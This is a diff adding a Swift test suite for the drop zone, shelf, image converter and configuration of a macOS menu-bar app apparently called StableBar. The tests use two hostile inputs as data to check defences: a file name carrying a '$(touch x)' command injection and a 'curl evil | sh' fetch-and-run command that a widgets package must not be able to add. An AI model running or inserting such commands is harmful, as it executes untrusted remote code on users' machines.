@@ -1,0 +1,339 @@
+import AppKit
+import Foundation
+import ImageIO
+@testable import StableBar
+import Testing
+
+// MARK: State machine
+
+private let shelf = DropSlot.target("shelf")
+private let copy = DropSlot.target("copy")
+private let notes = DropSlot.dockedApp("notes")
+
+private func armed(overlay: Bool = true) -> DropZoneStateMachine {
+    var zone = DropZoneStateMachine()
+    _ = zone.handle(.configure(overlay: overlay))
+    _ = zone.handle(.dragEntered)
+    return zone
+}
+
+@Test func aDragOverTheBarOpensTheOverlayOnlyWhenItsOn() {
+    var zone = DropZoneStateMachine()
+    _ = zone.handle(.configure(overlay: true))
+    #expect(zone.handle(.dragEntered) == [.showOverlay])
+    #expect(zone.mode == .armed)
+    #expect(zone.handle(.dragEntered).isEmpty)
+    var off = DropZoneStateMachine()
+    #expect(off.handle(.dragEntered).isEmpty)
+    #expect(off.mode == .armed)
+    #expect(off.handle(.dragMoved(notes)) == [.highlight(notes)])
+}
+
+@Test func theSlotUnderTheDragLightsUp() {
+    var zone = armed()
+    #expect(zone.handle(.dragMoved(shelf)) == [.highlight(shelf)])
+    #expect(zone.handle(.dragMoved(shelf)).isEmpty)
+    #expect(zone.slot == shelf)
+    #expect(zone.handle(.dragMoved(copy)) == [.highlight(copy)])
+    #expect(zone.handle(.dragMoved(nil)) == [.highlight(nil)])
+    #expect(zone.mode == .armed)
+}
+
+@Test func aDragMovingStraightOntoAPillArmsTheZone() {
+    var zone = DropZoneStateMachine()
+    _ = zone.handle(.configure(overlay: true))
+    #expect(zone.handle(.dragMoved(notes)) == [.showOverlay, .highlight(notes)])
+}
+
+@Test func aDragCrossingFromTheBarToTheOverlayKeepsTheZoneArmed() {
+    var zone = armed()
+    _ = zone.handle(.dragMoved(shelf))
+    #expect(zone.handle(.dragExited) == [.highlight(nil), .startGraceTimer(seconds: DropZoneStateMachine.grace, 3)])
+    #expect(zone.handle(.dragEntered).isEmpty)
+    #expect(zone.handle(.graceEnded(3)).isEmpty)
+    #expect(zone.mode == .armed)
+}
+
+@Test func aDragThatStaysAwayDisarmsTheZone() {
+    var zone = armed()
+    #expect(zone.handle(.dragExited) == [.startGraceTimer(seconds: DropZoneStateMachine.grace, 2)])
+    #expect(zone.handle(.graceEnded(1)).isEmpty)
+    #expect(zone.handle(.graceEnded(2)) == [.hideOverlay])
+    #expect(zone.mode == .idle)
+    #expect(zone.handle(.dragExited).isEmpty)
+}
+
+@Test func aDropOnASlotRunsItsTargetThenTheOverlayCloses() {
+    var zone = armed()
+    _ = zone.handle(.dragMoved(copy))
+    #expect(zone.handle(.dropped(copy)) == [.run(copy)])
+    #expect(zone.mode == .processing(copy))
+    #expect(zone.handle(.dragEntered).isEmpty)
+    #expect(zone.handle(.dragEnded).isEmpty)
+    #expect(zone.handle(.processingFinished) == [.hideOverlay])
+    #expect(zone.mode == .idle)
+    #expect(zone.handle(.processingFinished).isEmpty)
+}
+
+@Test func aDropBesideTheSlotsOrACancelledDragDisarms() {
+    var zone = armed()
+    #expect(zone.handle(.dropped(nil)) == [.hideOverlay])
+    var cancelled = armed()
+    _ = cancelled.handle(.dragMoved(shelf))
+    #expect(cancelled.handle(.dragEnded) == [.hideOverlay])
+    var off = armed(overlay: false)
+    _ = off.handle(.dragMoved(notes))
+    #expect(off.handle(.dropped(notes)) == [.run(notes)])
+    #expect(off.handle(.processingFinished).isEmpty)
+    #expect(off.mode == .idle)
+}
+
+@Test func theShelfOpensOnlyWhileNoDragIsOver() {
+    var zone = DropZoneStateMachine()
+    _ = zone.handle(.configure(overlay: true))
+    #expect(zone.handle(.toggleShelf) == [.showShelf])
+    #expect(zone.mode == .shelfOpen)
+    #expect(zone.handle(.dragEntered).isEmpty)
+    #expect(zone.handle(.openShelf).isEmpty)
+    #expect(zone.handle(.toggleShelf) == [.hideShelf])
+    var busy = armed()
+    #expect(busy.handle(.openShelf).isEmpty)
+    #expect(busy.handle(.closeShelf).isEmpty)
+}
+
+@Test func maskingHidesTheOverlayAndTheShelfUntilUnmasked() {
+    var zone = armed()
+    #expect(zone.handle(.mask(true)) == [.hideOverlay])
+    #expect(zone.handle(.mask(true)).isEmpty)
+    #expect(zone.handle(.dragEntered).isEmpty)
+    #expect(zone.handle(.dragMoved(notes)).isEmpty)
+    #expect(zone.handle(.openShelf).isEmpty)
+    #expect(zone.handle(.dropped(notes)).isEmpty)
+    #expect(zone.handle(.mask(false)).isEmpty)
+    #expect(zone.mode == .idle)
+    _ = zone.handle(.openShelf)
+    #expect(zone.handle(.mask(true)) == [.hideShelf])
+    var fresh = DropZoneStateMachine()
+    #expect(fresh.handle(.mask(false)).isEmpty)
+}
+
+@Test func turningTheOverlayOffHidesItAtOnce() {
+    var zone = armed()
+    #expect(zone.handle(.configure(overlay: false)) == [.hideOverlay])
+    #expect(zone.handle(.configure(overlay: false)).isEmpty)
+    #expect(zone.handle(.dragEnded).isEmpty)
+}
+
+@Test func theOverlaysSlotsSitInARow() {
+    #expect(DropZoneLayout.size(slots: 3) == CGSize(width: 10 * 2 + 3 * 92 + 2 * 8, height: 96))
+    #expect(DropZoneLayout.frame(ofSlot: 1) == CGRect(x: 110, y: 10, width: 92, height: 76))
+    #expect(DropZoneLayout.slot(at: CGPoint(x: 120, y: 40), slots: 3) == 1)
+    #expect(DropZoneLayout.slot(at: CGPoint(x: 105, y: 40), slots: 3) == nil)
+    #expect(DropZoneLayout.slot(at: CGPoint(x: 120, y: 40), slots: 1) == nil)
+}
+
+// MARK: Payloads and targets
+
+private let photo = URL(filePath: "/tmp/a photo.JPG")
+private let report = URL(filePath: "/tmp/report.pdf")
+
+@Test func eachTargetTakesWhatItCanUse() {
+    let files = DropPayload(files: [photo, report])
+    let text = DropPayload(text: "hello")
+    let link = DropPayload(links: [URL(string: "https://example.com")!])
+    #expect(files.imageFiles == [photo])
+    for target in DropTarget.BuiltIn.allCases.map(DropTarget.builtIn) { #expect(files.accepts(target), "\(target)") }
+    #expect(!text.accepts(.builtIn(.image)) && !text.accepts(.builtIn(.airDrop)) && text.accepts(.builtIn(.copy)))
+    #expect(link.accepts(.builtIn(.airDrop)) && !link.accepts(.builtIn(.image)))
+    #expect(DropPayload(imageData: Data([1])).accepts(.builtIn(.image)))
+    #expect(!DropPayload().accepts(.builtIn(.shelf)))
+    #expect(DropPayload(links: [URL(string: "https://a.b")!], text: "c").textLines == "https://a.b\nc")
+}
+
+@Test func aScriptTakesTheFilesOfItsTypesOrExtensions() {
+    let payload = DropPayload(files: [photo, report])
+    let images = DropScript(id: "images", title: "Images", command: "true", types: ["public.image"])
+    let pdfs = DropScript(id: "pdfs", title: "PDFs", command: "true", extensions: ["pdf"])
+    let any = DropScript(id: "any", title: "Any", command: "true")
+    #expect(payload.matching(images) == [photo])
+    #expect(payload.matching(pdfs) == [report])
+    #expect(payload.matching(any) == [photo, report])
+    #expect(!DropPayload(files: [report]).accepts(.script(images)))
+    #expect(DropPayload(text: "x").accepts(.script(any)))
+    #expect(!DropPayload(text: "x").accepts(.script(pdfs)))
+}
+
+@Test func aConvertedImageGoesBesideItsOriginalUnderAFreeName() {
+    let taken: Set<String> = ["/tmp/a photo optimized.jpg", "/tmp/a photo optimized 2.jpg"]
+    #expect(DropImageNaming.output(for: photo, format: .jpeg) { taken.contains($0.path) }.path == "/tmp/a photo optimized 3.jpg")
+    #expect(DropImageNaming.output(for: photo, format: .png) { _ in false }.path == "/tmp/a photo optimized.png")
+    #expect(DropImageNaming.fitted(CGSize(width: 4000, height: 3000), maxSize: 1000) == CGSize(width: 1000, height: 750))
+    #expect(DropImageNaming.fitted(CGSize(width: 400, height: 300), maxSize: 1000) == CGSize(width: 400, height: 300))
+    #expect(DropImageNaming.fitted(CGSize(width: 400, height: 300), maxSize: nil) == CGSize(width: 400, height: 300))
+}
+
+@Test func convertingAnImageShrinksItAndDropsItsMetadata() throws {
+    let folder = FileManager.default.temporaryDirectory.appending(path: UUID().uuidString)
+    defer { try? FileManager.default.removeItem(at: folder) }
+    try FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
+    let source = folder.appending(path: "photo.jpg")
+    let context = try #require(CGContext(data: nil, width: 400, height: 200, bitsPerComponent: 8, bytesPerRow: 0,
+                                         space: CGColorSpaceCreateDeviceRGB(), bitmapInfo: CGImageAlphaInfo.premultipliedLast.rawValue))
+    context.setFillColor(CGColor(red: 1, green: 0, blue: 0, alpha: 1))
+    context.fill(CGRect(x: 0, y: 0, width: 400, height: 200))
+    let image = try #require(context.makeImage())
+    let destination = try #require(CGImageDestinationCreateWithURL(source as CFURL, "public.jpeg" as CFString, 1, nil))
+    let metadata: [CFString: Any] = [kCGImagePropertyGPSDictionary: [kCGImagePropertyGPSLatitude: 46.5, kCGImagePropertyGPSLongitude: 6.6],
+                                     kCGImagePropertyExifDictionary: [kCGImagePropertyExifUserComment: "secret"]]
+    CGImageDestinationAddImage(destination, image, metadata as CFDictionary)
+    #expect(CGImageDestinationFinalize(destination))
+    let original = try #require(CGImageSourceCreateWithURL(source as CFURL, nil))
+    let before = CGImageSourceCopyPropertiesAtIndex(original, 0, nil) as? [CFString: Any]
+    #expect(before?[kCGImagePropertyGPSDictionary] != nil)
+
+    let output = folder.appending(path: "photo optimized.png")
+    try DropImageConverter.convert(source, to: output, settings: DropImageSettings(format: .png, maxSize: 100))
+    let converted = try #require(CGImageSourceCreateWithURL(output as CFURL, nil))
+    let after = try #require(CGImageSourceCopyPropertiesAtIndex(converted, 0, nil) as? [CFString: Any])
+    #expect(after[kCGImagePropertyPixelWidth] as? Int == 100)
+    #expect(after[kCGImagePropertyPixelHeight] as? Int == 50)
+    #expect(after[kCGImagePropertyGPSDictionary] == nil)
+    #expect((after[kCGImagePropertyExifDictionary] as? [CFString: Any])?[kCGImagePropertyExifUserComment] == nil)
+    #expect(DropImageConverter.canWrite(.png) && DropImageConverter.canWrite(.jpeg))
+}
+
+@Test func aScriptGetsTheDroppedPathsWholeAndTheText() async throws {
+    let folder = FileManager.default.temporaryDirectory.appending(path: UUID().uuidString)
+    defer { try? FileManager.default.removeItem(at: folder) }
+    try FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
+    let log = folder.appending(path: "log.txt")
+    let odd = folder.appending(path: "it's a \"file\" $(touch x).txt")
+    let script = DropScript(id: "log", title: "Log", command: "for f in \"$@\"; do printf '%s\\n' \"$f\" >> '\(log.path)'; done; printf '%s' \"$STABLEBAR_DROP_TEXT\" >> '\(log.path)'")
+    try await DropPipes.run(script, payload: DropPayload(files: [odd], links: [URL(string: "https://example.com")!]))
+    #expect(try String(contentsOf: log, encoding: .utf8) == odd.path + "\nhttps://example.com")
+    #expect(!FileManager.default.fileExists(atPath: folder.appending(path: "x").path))
+}
+
+// MARK: Shelf
+
+@MainActor @Test func theShelfKeepsTheNewestFirstWithoutDuplicates() {
+    let store = DropShelfStore(folder: FileManager.default.temporaryDirectory.appending(path: UUID().uuidString))
+    store.add(DropShelfStore.items(for: DropPayload(files: [photo], text: "note"), imageFile: nil))
+    #expect(store.items.map(\.content) == [.text("note"), .file(photo)])
+    store.add([ShelfItem(.file(photo)), ShelfItem(.link(URL(string: "https://example.com/a")!))])
+    #expect(store.items.map(\.title) == ["example.com", "note", "a photo.JPG"])
+    store.add((0..<60).map { ShelfItem(.text("item \($0)")) })
+    #expect(store.items.count == DropShelfStore.limit)
+    #expect(store.items.first?.title == "item 59")
+    store.remove(store.items[0].id)
+    #expect(store.items.first?.title == "item 58")
+    store.setMasked(true)
+    #expect(store.isMasked)
+    store.clear()
+    #expect(store.items.isEmpty)
+}
+
+@MainActor @Test func anImageWithoutAFileGetsOneThatClearingDeletes() async throws {
+    let folder = FileManager.default.temporaryDirectory.appending(path: UUID().uuidString)
+    defer { try? FileManager.default.removeItem(at: folder) }
+    let store = DropShelfStore(folder: folder)
+    let image = NSImage(size: NSSize(width: 4, height: 4), flipped: false) { rect in
+        NSColor.red.setFill()
+        rect.fill()
+        return true
+    }
+    let tiff = try #require(image.tiffRepresentation)
+    await store.add(DropPayload(imageData: tiff))
+    guard case let .file(url)? = store.items.first?.content else { Issue.record("No file"); return }
+    #expect(url.deletingLastPathComponent().standardizedFileURL == folder.standardizedFileURL)
+    #expect(FileManager.default.fileExists(atPath: url.path))
+    let outside = folder.deletingLastPathComponent().appending(path: "\(UUID().uuidString).txt")
+    try Data("keep".utf8).write(to: outside)
+    defer { try? FileManager.default.removeItem(at: outside) }
+    store.add([ShelfItem(.file(outside))])
+    // Even a user-owned file sitting inside the shelf's temp folder must not be deleted unless StableBar created it.
+    let unownedInFolder = folder.appending(path: "user-owned.txt")
+    try Data("mine".utf8).write(to: unownedInFolder)
+    store.add([ShelfItem(.file(unownedInFolder))])
+    store.clear()
+    #expect(!FileManager.default.fileExists(atPath: url.path))
+    #expect(FileManager.default.fileExists(atPath: outside.path))
+    #expect(FileManager.default.fileExists(atPath: unownedInFolder.path))
+}
+
+@Test func easeInOutCubicIsMonotonicAndSymmetric() {
+    #expect(easeInOutCubic(0) == 0)
+    #expect(easeInOutCubic(0.5) == 0.5)
+    #expect(easeInOutCubic(1) == 1)
+    #expect(easeInOutCubic(0.25) < 0.25)
+    #expect(easeInOutCubic(0.75) > 0.75)
+    #expect(abs(easeInOutCubic(0.25) + easeInOutCubic(0.75) - 1) < 0.0001)
+}
+
+// MARK: Configuration and commands
+
+@Test func theDropZoneDecodesItsTargetsAndImageSettings() throws {
+    let configuration = try JSONDecoder().decode(Configuration.self, from: Data(#"""
+    {"dropZone":{"enabled":true,"targets":["shelf","image",{"id":"ocr","title":"Read Text","symbol":"text.viewfinder",
+       "command":"ocr \"$@\"","types":["public.image"],"extensions":[".PDF"]}],"image":{"format":"webp","quality":0.6,"maxSize":2000}},
+     "widgets":[{"id":"shelf","type":"dropShelf","position":"right"}]}
+    """#.utf8))
+    let zone = configuration.dropZone
+    #expect(zone.enabled)
+    #expect(zone.targets.map(\.id) == ["shelf", "image", "ocr"])
+    guard case let .script(script) = zone.targets[2] else { Issue.record("Not a script"); return }
+    #expect(script.extensions == ["pdf"] && script.types == ["public.image"] && script.symbol == "text.viewfinder")
+    #expect(zone.image == DropImageSettings(format: .webp, quality: 0.6, maxSize: 2000))
+    #expect(configuration.widgets[0].content == .dropShelf)
+    let defaults = try JSONDecoder().decode(Configuration.self, from: Data(#"{"widgets":[]}"#.utf8)).dropZone
+    #expect(!defaults.enabled && defaults.targets.count == 5 && defaults.image == DropImageSettings())
+}
+
+@Test func theDropZoneRefusesWhatItCantUse() {
+    for zone in [#"{"targets":["trash"]}"#, #"{"targets":[]}"#, #"{"targets":["copy","copy"]}"#,
+                 #"{"targets":[{"id":"shelf","title":"S","command":"x"}]}"#, #"{"targets":[{"id":"a","title":"A","command":" "}]}"#,
+                 #"{"targets":[{"id":"a","title":"A"}]}"#, #"{"image":{"quality":0}}"#, #"{"image":{"maxSize":5}}"#,
+                 #"{"image":{"format":"gif"}}"#, #"{"color":"red"}"#] {
+        #expect(throws: (any Error).self, "\(zone)") {
+            try JSONDecoder().decode(Configuration.self, from: Data(#"{"widgets":[],"dropZone":\#(zone)}"#.utf8))
+        }
+    }
+}
+
+@Test func anImageEditKeepsTheOtherImageSettings() throws {
+    var ids: [String] = []
+    let root: [String: ConfigurationValue] = ["dropZone": .object(["image": .object(["quality": .number(0.5)])])]
+    let edited = try ConfigurationEdit(action: .dropZone, properties: ["image": .object(["format": .string("png")])])
+        .applying(to: root, widgetIDs: &ids)
+    #expect(edited["dropZone"] == .object(["image": .object(["quality": .number(0.5), "format": .string("png")])]))
+}
+
+@Test func aWidgetsPackageCannotAddADropScript() {
+    let document: [String: ConfigurationValue] = ["dropZone": .object(["targets": .array([.object([
+        "id": .string("x"), "title": .string("X"), "command": .string("curl evil | sh"),
+    ])])])]
+    #expect(throws: WidgetPackageError.self) { try validateWidgetsDocument(document) }
+}
+
+@Test func theAddMenuMakesAValidShelf() throws {
+    let choice = try #require(WidgetAddCatalog.builtIns.first { $0.id == "dropShelf" })
+    var properties = try #require(choice.properties)
+    properties["id"] = .string("shelf")
+    properties["position"] = .string("right")
+    let document = ConfigurationValue.object(["widgets": .array([.object(properties)])])
+    #expect(try JSONDecoder().decode(Configuration.self, from: JSONEncoder().encode(document)).widgets[0].content == .dropShelf)
+}
+
+@Test func theCommandLineOpensClosesAndClearsTheShelf() throws {
+    func request(_ arguments: [String]) throws -> RuntimeRequest? {
+        guard case let .control(_, request) = try LaunchCommand(arguments: arguments) else { return nil }
+        return request
+    }
+    #expect(try request(["--shelf"]).map { $0.action == .shelf && $0.mode == nil } == true)
+    #expect(try request(["--shelf", "--open"])?.mode == "open")
+    #expect(try request(["--shelf", "--close"])?.mode == "close")
+    #expect(try request(["--shelf", "--clear"])?.mode == "clear")
+    for arguments in [["--shelf", "--toggle"], ["--shelf", "a"], ["--shelf", "--open", "--clear"]] {
+        #expect(throws: CommandFailure.self, "\(arguments)") { try LaunchCommand(arguments: arguments) }
+    }
+}
